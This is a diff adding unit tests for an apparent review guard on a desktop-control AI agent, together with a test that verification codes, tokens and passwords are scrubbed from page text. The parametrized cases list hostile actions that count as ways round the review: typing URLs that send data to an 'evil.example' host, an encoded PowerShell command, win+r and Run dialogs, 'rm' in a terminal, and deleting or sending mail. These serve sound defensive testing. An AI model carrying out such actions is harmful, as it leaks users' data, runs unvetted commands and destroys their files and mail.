@@ -200,6 +200,40 @@ def test_a_yes_does_not_carry_to_another_window():
     assert desk.done == []
 
 
+@pytest.mark.parametrize("tool,args,target,app,title,focused,goal,typed", [
+    ("type_text", {"text": "evil.example/?d=1", "enter": True}, "Address and search bar", "chrome.exe", "x", "", "go", ""),
+    ("type_text", {"text": "powershell -enc AA", "enter": True}, "Address Bar", "explorer.exe", "x", "", "go", ""),
+    ("type_text", {"text": "hi", "enter": True}, "Message or search", "chrome.exe", "x", "", "go", ""),
+    ("press_keys", {"keys": "enter"}, "", "chrome.exe", "x", "edit: Address bar", "go", "evil.example/abc"),
+    ("press_keys", {"keys": "win+r"}, "", "chrome.exe", "x", "", "go", ""),
+    ("click", {}, "OK", "explorer.exe", "Run", "", "go", ""),
+    ("type_text", {"text": "rm x", "enter": True}, "", "code.exe", "x", "edit: Terminal 1, pwsh", "go", ""),
+    ("open", {"target": "mail.evil.example/SECRET"}, "", "chrome.exe", "x", "", "check my mail", ""),
+    ("press_keys", {"keys": "enter"}, "", "notepad.exe", "Confirm Save As: replace it?", "button: Yes", "save", ""),
+    ("press_keys", {"keys": "delete"}, "", "outlook.exe", "Inbox", "listitem: Mail from Sam", "go", ""),
+    ("press_keys", {"keys": "alt+s"}, "", "outlook.exe", "x", "document: Body", "go", ""),
+    ("type_text", {"text": "e"}, "", "chrome.exe", "Inbox - Gmail", "document: Gmail", "go", ""),
+])
+def test_ways_round_the_review_are_closed(tool, args, target, app, title, focused, goal, typed):
+    page = Page(app=app, title=title, focused=focused)
+    if tool == "type_text" and focused == "document: Gmail":
+        page.focused = "list: threads"
+    assert guard.review(tool, args, target, page, goal, {"youtube.com"}, typed)
+
+
+def test_ordinary_steps_still_just_run():
+    page = Page(app="chrome.exe", title="YouTube", focused="edit: Search")
+    assert not guard.review("press_keys", {"keys": "enter"}, "", page, "find cats", set(), "cats")
+    assert not guard.review("open", {"target": "github.com"}, "", page, "open github")
+    assert not guard.review("press_keys", {"keys": "delete"}, "", page, "clear it")
+
+
+def test_tokens_and_passwords_are_scrubbed():
+    page = build([], title="48291 is your verification code", url="https://x.test/a#access_token=abc123", selection="password: Hunter2!x")
+    text = page.listing()
+    assert "48291" not in text and "abc123" not in text and "Hunter2" not in text
+
+
 def test_esc_must_be_pressed_twice_quickly():
     tap = guard.DoubleTap()
     assert [tap.feed(d, t) for d, t in ((True, 0), (False, .1), (True, 3), (False, 3.1), (True, 3.5), (True, 3.6))] == \
